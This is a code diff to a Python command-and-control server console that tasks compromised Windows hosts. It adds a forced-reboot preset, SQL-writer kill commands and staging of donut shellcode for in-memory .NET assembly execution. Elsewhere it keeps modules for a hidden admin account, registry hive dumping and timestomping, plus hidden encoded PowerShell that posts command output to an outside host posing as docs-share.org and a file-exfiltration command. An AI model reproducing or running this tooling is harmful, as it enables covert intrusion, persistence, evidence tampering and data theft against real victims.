@@ -1,13 +1,17 @@
 import http.server
 import ssl
+import struct
 import sys
 import os
+import tempfile
 import threading
 import base64
 import time
 import random
-from rich.console import Console
+from rich.console import Console, Group
+from rich.live import Live
 from rich.table import Table
+from rich.text import Text
 from prompt_toolkit import PromptSession
 from prompt_toolkit.completion import WordCompleter
 from prompt_toolkit.lexers import Lexer
@@ -36,6 +40,9 @@ SESSION_LOCK = threading.Lock()
 CURRENT_SESSION_ID = None
 
 _MOUSE_DIR = os.path.dirname(os.path.abspath(__file__))
+# Staged wire format: tag (1) + uint32 LE total_staged (4) + donut shellcode.
+# total_staged must equal 5 + len(donut). Cap matches asm execute_assembly (cmp eax, 0x10000000).
+_EXECASM_MAX_STAGED = 0x10000000
 _ADJECTIVES_PATH = os.path.join(_MOUSE_DIR, 'adjectives.txt')
 _ENOUNS_PATH = os.path.join(_MOUSE_DIR, 'enouns.txt')
 _SESSION_WORDS = None
@@ -123,8 +130,8 @@ PROMPT_STYLE = "grey50"
 MODULES = {}
 
 MODULE_DESC = {
-    'pipes':     'exec via cmd and capture output',
-    'kill':      'commit suicide',
+    'pipes':     'exec commands and capture output',
+    'kill':      'attempt suicide',
     'dumphives': 'dump registry hives',
     'stomp':     'timestomp preset paths',
     'newadmin':   'hidden local admin',
@@ -150,6 +157,8 @@ PRESETS = {
     'ls':'dir',
     'time':'time /t & date /t',
 
+    'reboot':'shutdown /r /t 0 /f',
+
     'dir:users':'dir c:\\users',
     'dir:programdata':'dir c:\\Programdata',
     'dir:events':'dir c:\\Programdata\\Events',
@@ -165,6 +174,8 @@ PRESETS = {
     'clean:tasks':'if exist "C:\\ProgramData\\Tasks" rmdir /s /q "C:\\ProgramData\\Tasks"',
     'clean:user':'net user LocalSvc /delete',
     'pskill':'taskkill /PID',
+    'sql:kill':'taskkill /F /IM sqlwriter.exe',
+    'sql:list':'tasklist /FI "IMAGENAME eq sqlwriter.exe"',
 
     'reg:token':'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v LocalAccountTokenFilterPolicy',
     'reg:runkey':'reg query "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"',
@@ -213,6 +224,50 @@ def get_session_by_ip(ip):
 def log(msg):
     console.print(msg)
 
+
+_pending_live = None
+_pending_lock = threading.Lock()
+
+
+def _pending_n(session):
+    return len(session.cmd_queue) + len(session.task_queue) + (1 if session.pending_task else 0)
+
+
+def _pending_ui_sync(session):
+    global _pending_live, CURRENT_SESSION_ID
+    if CURRENT_SESSION_ID is None or session.id != CURRENT_SESSION_ID:
+        return
+    n = _pending_n(session)
+    with _pending_lock:
+        if n <= 0:
+            if _pending_live is not None:
+                try:
+                    _pending_live.stop()
+                except Exception:
+                    pass
+                _pending_live = None
+            return
+        line = Text.from_markup(f"[sky_blue2]▂▃▄▅▆▇▉[/sky_blue2]")
+        render = Group(line, Text("\n"))
+        if _pending_live is None:
+            _pending_live = Live(render, console=console, transient=True, refresh_per_second=10)
+            _pending_live.start()
+            console.show_cursor(True)
+        else:
+            _pending_live.update(render)
+
+
+def _pending_ui_clear():
+    global _pending_live
+    with _pending_lock:
+        if _pending_live is not None:
+            try:
+                _pending_live.stop()
+            except Exception:
+                pass
+            _pending_live = None
+
+
 def _parse_fingerprint(session, output):
     if 'OS Name:' not in output:
         return
@@ -256,56 +311,59 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                         COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
                         + [s.display_id for s in SESSIONS.values()]
                     )
-            
-            session.checkin()
 
-            if session.pending_task:
-                _, label = session.pending_task
-                session.pending_task = None
-                session.loaded_modules.add(label)
-                log(f"[grey74][♱] Sent: {label}[/grey74]\n")
+            try:
+                session.checkin()
 
-            if session.task_queue:
-                task_file = session.task_queue.pop(0)
-                if os.path.exists(task_file):
-                    log(f"[grey74][⊹] Sending module: {task_file}[/grey74]")
-                    with open(task_file, "rb") as f:
-                        payload = f.read()
-                    self.send_response(200)
-                    self.send_header('Content-type', 'application/octet-stream')
-                    self.send_header('Content-Length', len(payload))
-                    self.end_headers()
-                    self.wfile.write(payload)
-                    basename = os.path.basename(task_file)
-                    pending = getattr(session, 'pending_label', None)
-                    if pending:
-                        label = pending
-                        session.pending_label = None
-                    elif basename.startswith('tmp'):
-                        label = 'task'
+                if session.pending_task:
+                    _, label = session.pending_task
+                    session.pending_task = None
+                    session.loaded_modules.add(label)
+                    log(f"[grey74][♱] Sent: {label}[/grey74]\n")
+
+                if session.task_queue:
+                    task_file = session.task_queue.pop(0)
+                    if os.path.exists(task_file):
+                        log(f"[grey74][⊹] Sending module: {task_file}[/grey74]")
+                        with open(task_file, "rb") as f:
+                            payload = f.read()
+                        self.send_response(200)
+                        self.send_header('Content-type', 'application/octet-stream')
+                        self.send_header('Content-Length', len(payload))
+                        self.end_headers()
+                        self.wfile.write(payload)
+                        basename = os.path.basename(task_file)
+                        pending = getattr(session, 'pending_label', None)
+                        if pending:
+                            label = pending
+                            session.pending_label = None
+                        elif basename.startswith('tmp'):
+                            label = 'task'
+                        else:
+                            label = basename.replace('.bin', '')
+                        session.pending_task = (task_file, label)
+                        return
                     else:
-                        label = basename.replace('.bin', '')
-                    session.pending_task = (task_file, label)
+                        log(f"[-] Task file not found: {task_file}")
+
+                if session.cmd_queue:
+                    cmd = session.cmd_queue.pop(0)
+                    cmd_bytes = cmd.encode('utf-8')
+                    log(f"[grey74][⊹] Executing: {cmd}[/grey74]")
+                    self.send_response(200)
+                    self.send_header('Content-type', 'text/plain')
+                    self.send_header('Content-Length', len(cmd_bytes))
+                    self.end_headers()
+                    self.wfile.write(cmd_bytes)
                     return
-                else:
-                    log(f"[-] Task file not found: {task_file}")
 
-            if session.cmd_queue:
-                cmd = session.cmd_queue.pop(0)
-                cmd_bytes = cmd.encode('utf-8')
-                log(f"[grey74][⊹] Executing: {cmd}[/grey74]")
                 self.send_response(200)
-                self.send_header('Content-type', 'text/plain')
-                self.send_header('Content-Length', len(cmd_bytes))
+                self.send_header('Content-type', 'application/octet-stream')
+                self.send_header('Content-Length', 0)
                 self.end_headers()
-                self.wfile.write(cmd_bytes)
                 return
-
-            self.send_response(200)
-            self.send_header('Content-type', 'application/octet-stream')
-            self.send_header('Content-Length', 0)
-            self.end_headers()
-            return
+            finally:
+                _pending_ui_sync(session)
 
         log(f"[grey39][⊹] Request: {self.path} from {self.client_address[0]}[/grey39]")
 
@@ -391,6 +449,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     _parse_fingerprint(session, decoded)
                 w = console.width
                 log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]")
+                _pending_ui_sync(session)
             else:
                 w = console.width
                 log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]")
@@ -409,7 +468,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'use', 'back', 'modules', 'task', 'execasm', 'download', 'help', 'terminate', 's', 'q']
+COMMANDS = ['mice', 'sessions', 'use', 'back', 'reset', 'modules', 'task', 'execasm', 'download', 'help', 'terminate', 's', 'q']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -466,9 +525,11 @@ def command_input_thread():
                 console.print("[grey74]  mice              - list mice[/]")
                 console.print("[grey74]  use <token>       - select mouse (adj+noun id)[/]")
                 console.print("[grey74]  back              - deselect mouse[/]")
+                console.print("[grey74]  reset             - clear queues & fingerprint; new token (same IP)[/]")
                 console.print("[grey74]  mode (raw/ps)     - get/set command mode[/]")
                 console.print("[grey74]  modules           - list available modules[/]")
                 console.print("[grey74]  task <file>       - queue a .bin file by path[/]")
+                console.print("[grey74]  execasm [--remote] <exe> - donut .NET; --remote runs in cmd child (survives Environment.Exit)[/]")
                 console.print("[grey74]  download <path>   - exfil a remote file[/]")
                 console.print(f"[grey74]  presets: {', '.join(sorted(PRESETS.keys()))}[/]")
                 if MODULES:
@@ -501,6 +562,7 @@ def command_input_thread():
                         d = SESSIONS[tid].display_id
                         PROMPT_TEXT = f"𓊆{d}𓊇 MOUSE ► "
                         console.print(f"[grey58]\n ╰› {d}\n[/grey58]")
+                        _pending_ui_sync(SESSIONS[tid])
                     else:
                         console.print("[-] Invalid session token", style="red")
                 else:
@@ -510,6 +572,48 @@ def command_input_thread():
             elif base_cmd == 'back':
                 CURRENT_SESSION_ID = None
                 PROMPT_TEXT = "trap ► "
+                _pending_ui_clear()
+                continue
+
+            elif base_cmd == 'reset':
+                if CURRENT_SESSION_ID is None:
+                    console.print("[-] No session selected.", style="red")
+                    continue
+                old_id = CURRENT_SESSION_ID
+                session = SESSIONS[old_id]
+                ip = session.ip
+
+                def _unlink_ephemeral_task(path):
+                    if not path or not os.path.isfile(path):
+                        return
+                    try:
+                        real = os.path.realpath(path)
+                        tdir = os.path.realpath(tempfile.gettempdir())
+                        if real.startswith(tdir) and os.path.basename(path).startswith("tmp"):
+                            os.unlink(path)
+                    except OSError:
+                        pass
+
+                for path in list(session.task_queue):
+                    _unlink_ephemeral_task(path)
+                if session.pending_task:
+                    _unlink_ephemeral_task(session.pending_task[0])
+
+                sid, disp = _alloc_session_id()
+                new_sess = Session(sid, ip, disp)
+                del SESSIONS[old_id]
+                SESSIONS[sid] = new_sess
+                CURRENT_SESSION_ID = sid
+                PROMPT_TEXT = f"𓊆{disp}𓊇 MOUSE ► "
+                pt_completer.words = (
+                    COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
+                    + [s.display_id for s in SESSIONS.values()]
+                )
+                console.print(
+                    f"[𝒊] Reset: cleared queues and fingerprint; {old_id} → {disp} ({sid})",
+                    style="grey50",
+                )
+                _pending_ui_sync(new_sess)
                 continue
 
             elif base_cmd == 'modules':
@@ -555,6 +659,7 @@ def command_input_thread():
                 d = SESSIONS[tid].display_id
                 PROMPT_TEXT = f"𓊆{d}𓊇 MOUSE ► "
                 console.print(f"[grey58]\n ╰› {d}\n[/grey58]")
+                _pending_ui_sync(SESSIONS[tid])
                 continue
 
             if CURRENT_SESSION_ID is None:
@@ -570,6 +675,7 @@ def command_input_thread():
                     mod_path = MODULES[base_cmd]
                     session.task_queue.append(mod_path)
                     console.print(f"[𝒊] Queued module: {base_cmd}", style="grey50")
+                    _pending_ui_sync(session)
                 continue
 
             if base_cmd == 'terminate':
@@ -583,6 +689,7 @@ def command_input_thread():
                 session.task_queue.insert(0, mod_path)
                 session.pending_label = 'terminate'
                 console.print("[𓉸] Queued kill signal", style="grey50")
+                _pending_ui_sync(session)
                 continue
 
             if base_cmd in PRESETS:
@@ -592,14 +699,23 @@ def command_input_thread():
                     preset_cmd = f"{preset_cmd} {args}"
                 session.cmd_queue.append(preset_cmd)
                 console.print(f"[𝒊] Queued: {base_cmd}", style="grey50")
+                _pending_ui_sync(session)
                 continue
 
             if base_cmd == 'execasm':
-                if len(parts) < 2:
-                    console.print("[-] Usage: execasm <file.exe> [args...]  (resolved under /tools/)", style="red")
+                rest = parts[1:]
+                remote = False
+                if rest and rest[0].lower() == '--remote':
+                    remote = True
+                    rest = rest[1:]
+                if len(rest) < 1:
+                    console.print(
+                        "[-] Usage: execasm [--remote] <file.exe> [args...]  (paths under /tools/)",
+                        style="red",
+                    )
                 else:
-                    local_exe, exe_path = _execasm_resolve_tool(parts[1])
-                    asm_params = ' '.join(parts[2:]) if len(parts) > 2 else ''
+                    local_exe, exe_path = _execasm_resolve_tool(rest[0])
+                    asm_params = ' '.join(rest[1:]) if len(rest) > 1 else ''
                     if local_exe is None:
                         tools_hint = os.path.join(_MOUSE_DIR, 'tools')
                         console.print(
@@ -620,12 +736,35 @@ def command_input_thread():
                                 console.print(f"[-] donut failed: {r.stderr.strip()}", style="red")
                             else:
                                 payload = open(tmp_bin, 'rb').read()
-                                with open(tmp_staged, 'wb') as f:
-                                    f.write(b'\xfd' + payload)
                                 os.unlink(tmp_bin)
-                                session.task_queue.append(tmp_staged)
-                                label = f"{exe_path} {asm_params}".strip()
-                                console.print(f"[𝒊] Queued execasm: {label} ({len(payload)+1} bytes)", style="grey50")
+                                tag = b'\xfb' if remote else b'\xfd'
+                                total_staged = 5 + len(payload)
+                                if total_staged > _EXECASM_MAX_STAGED:
+                                    console.print(
+                                        f"[-] Donut payload too large ({total_staged} bytes wire); max {_EXECASM_MAX_STAGED} (~256 MiB staged).",
+                                        style="red",
+                                    )
+                                else:
+                                    staged = tag + struct.pack("<I", total_staged) + payload
+                                    with open(tmp_staged, 'wb') as f:
+                                        f.write(staged)
+                                    session.task_queue.append(tmp_staged)
+                                    label = f"{exe_path} {asm_params}".strip()
+                                    session.pending_label = label
+                                    mode = 'execasm-remote' if remote else 'execasm'
+                                    console.print(
+                                        f"[𝒊] Queued {mode}: {label} ({total_staged} bytes staged)",
+                                        style="grey50",
+                                    )
+                                    if remote:
+                                        console.print(
+                                            "[grey58]  Remote: donut runs in a suspended cmd child; output is capped like other pipe captures.[/grey58]",
+                                        )
+                                    else:
+                                        console.print(
+                                            "[grey58]  In-process: if the assembly calls Environment.Exit, the beacon process exits. Use execasm --remote.[/grey58]",
+                                        )
+                                    _pending_ui_sync(session)
                         except FileNotFoundError:
                             console.print("[-] go not found in PATH", style="red")
 
@@ -634,6 +773,7 @@ def command_input_thread():
                     task_file = cmd[5:].strip()
                     session.task_queue.append(task_file)
                     console.print(f"[𝒊] Queued task: {task_file}", style="grey50")
+                    _pending_ui_sync(session)
                 else:
                     console.print("[-] Usage: task <filename>", style="red")
 
@@ -653,6 +793,7 @@ def command_input_thread():
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
                     console.print(f"[𝒊] Queued download: {remote_path}", style="grey58")
+                    _pending_ui_sync(session)
                 else:
                     console.print("[-] Usage: download <remote_path>", style="red")
 
@@ -660,12 +801,14 @@ def command_input_thread():
                 if session.mode == 'raw':
                     session.cmd_queue.append(cmd)
                     console.print(f"[𝒊] Queued: {cmd}", style="grey58")
+                    _pending_ui_sync(session)
                 else:
                     raw_ps = f'[System.Net.ServicePointManager]::Expect100Continue = $false; $o=({cmd} *>&1 | Out-String); if ([string]::IsNullOrEmpty($o)) {{ $o = " " }}; $b=[System.Text.Encoding]::UTF8.GetBytes($o); iwr https://docs-share.org///results -UseBasicParsing -Method POST -Body $b'
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
                     console.print(f"[𝒊] Queued: {cmd}", style="grey58")
+                    _pending_ui_sync(session)
 
         except EOFError:
             break
